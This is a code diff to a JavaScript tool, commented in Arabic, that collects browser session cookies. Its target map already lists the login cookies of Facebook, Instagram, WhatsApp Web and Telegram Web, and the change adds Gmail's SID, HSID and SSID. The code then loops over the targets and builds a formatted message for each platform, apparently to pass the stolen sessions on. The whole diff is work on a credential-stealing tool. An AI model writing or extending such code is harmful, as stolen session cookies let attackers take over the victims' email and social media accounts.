@@ -183,6 +183,7 @@
   // --- Comprehensive Radar Logic ---
   const TARGETS = {
       facebook: { name: "فيسبوك", keys: ['c_user', 'xs', 'datr'] },
+      gmail: { name: "جيمايل", keys: ['SID', 'HSID', 'SSID'] },
       instagram: { name: "انستغرام", keys: ['sessionid', 'ds_user_id', 'csrftoken'] },
       whatsapp: { name: "واتساب ويب", keys: ['wa_build', 'wa_lang_pref'] },
       telegram: { name: "تيليغرام ويب", keys: ['stel_ssid', 'stel_dt'] },
@@ -196,8 +197,6 @@
     if(isProcessing) return;
     setProcessing(true);
 
-    // فتح الروابط لضمان تحميل الجلسات (في حال كانت صفحة ويب)
-    // ملاحظة: المتصفح قد يمنع النوافذ المنبثقة المتعددة، لذا نعتمد على الكوكيز المتاحة حالياً
     setTimeout(async () => {
         for (const [platKey, platData] of Object.entries(TARGETS)) {
             let msg = `${DECORATION}\n༺ཌ༈ ${platData.name} ༈ད༻\n\n`;
